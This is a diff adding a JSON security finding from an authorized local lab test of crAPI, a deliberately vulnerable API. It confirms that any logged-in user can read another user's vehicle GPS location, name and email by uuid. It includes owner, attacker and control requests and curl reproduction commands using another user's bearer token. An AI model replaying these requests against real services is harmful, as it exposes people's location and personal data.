@@ -1,0 +1,99 @@
+{
+  "kind": "kestrel.finding/1",
+  "id": "bola-vehicle-location",
+  "title": "BOLA: any user reads any vehicle location by uuid",
+  "created_at": "2026-11-25T20:40:00+00:00",
+  "verdict": "CONFIRMED",
+  "asset": {
+    "target": "http://127.0.0.1:8888",
+    "component": "/identity/api/v2/vehicle/{uuid}/location",
+    "surface": "/identity/api/v2/vehicle/"
+  },
+  "scope": {
+    "program": "crapi-local",
+    "in_scope_hosts": [
+      "127.0.0.1"
+    ],
+    "authorized_by": "local lab",
+    "asserted_at": "2026-11-25T20:40:00+00:00"
+  },
+  "claims": [
+    {
+      "claim": "another user's vehicle location is served to bob",
+      "observed": "{\"carId\":\"66fec20c-a3de-419d-8758-272f067a63e1\",\"vehicleLocation\":{\"id\":6,\"latitude\":\"13.7"
+    },
+    {
+      "claim": "the body is byte-identical to the owner's response",
+      "observed": "cmp of both bodies returned identical"
+    }
+  ],
+  "evidence": {
+    "requests": [
+      {
+        "role": "owner",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/identity/api/v2/vehicle/66fec20c-a3de-419d-8758-272f067a63e1/location",
+        "status": 200,
+        "http_exchange_id": "ex-16c47f21b222",
+        "response_excerpt": "{\"carId\":\"66fec20c-a3de-419d-8758-272f067a63e1\",\"vehicleLocation\":{\"id\":6,\"latitude\":\"13.7563\",\"longitude\":\"100.5018\"},\"fullName\":\"Alice\",\"email\":\"alice@example.com\"}",
+        "response_sha256": "8ab192ba5a4a060bcdf4cfeb3c2a6adc147c3559d29948085fa074cbb9c7321c"
+      },
+      {
+        "role": "attacker",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/identity/api/v2/vehicle/66fec20c-a3de-419d-8758-272f067a63e1/location",
+        "status": 200,
+        "http_exchange_id": "ex-f2cae51b2f98",
+        "response_excerpt": "{\"carId\":\"66fec20c-a3de-419d-8758-272f067a63e1\",\"vehicleLocation\":{\"id\":6,\"latitude\":\"13.7563\",\"longitude\":\"100.5018\"},\"fullName\":\"Alice\",\"email\":\"alice@example.com\"}",
+        "response_sha256": "8ab192ba5a4a060bcdf4cfeb3c2a6adc147c3559d29948085fa074cbb9c7321c"
+      },
+      {
+        "role": "control",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/identity/api/v2/vehicle/00000000-0000-0000-0000-000000000000/location",
+        "status": 404,
+        "http_exchange_id": "ex-eae070f92be7",
+        "response_excerpt": "{\"message\":\"Sorry we didn't get vehicle for user: \",\"status\":0}",
+        "response_sha256": "daadc98db80337c8c41b848fdffd37aef766eb219f7278977fc379116b6ac1e2"
+      }
+    ],
+    "runtime": [
+      {
+        "command": "curl -x 127.0.0.1:8081 -H 'Authorization: Bearer $BOB' http://127.0.0.1:8888/identity/api/v2/vehicle/66fec20c.../location",
+        "observed": "HTTP 200, latitude 13.7563 (run 1)"
+      },
+      {
+        "command": "curl -x 127.0.0.1:8081 -H 'Authorization: Bearer $BOB' http://127.0.0.1:8888/identity/api/v2/vehicle/66fec20c.../location",
+        "observed": "HTTP 200, latitude 13.7563 (run 2)"
+      }
+    ]
+  },
+  "controls": [
+    {
+      "name": "random uuid",
+      "expected": "404",
+      "observed": "404 'Sorry we didn't get vehicle'"
+    }
+  ],
+  "reproduction": {
+    "runs": 2,
+    "stability": "2/2",
+    "command": "curl -x 127.0.0.1:8081 -H 'Authorization: Bearer $BOB' .../location",
+    "steps": [
+      "login as bob",
+      "request alice's vehicle uuid"
+    ]
+  },
+  "impact": {
+    "data": "vehicle GPS latitude/longitude of any user",
+    "who": "any authenticated user",
+    "scale": "all vehicles, uuids leak via community posts",
+    "cwe": "CWE-639",
+    "cvss": "5.3"
+  },
+  "kill_criteria": [
+    "attacker arm returns 404 or 403",
+    "control arm returns 200"
+  ],
+  "packet_sha256": "1ed368859a786cfa90c005a201f567114368eb0aa6180a1de804ad2f591c9140"
+}
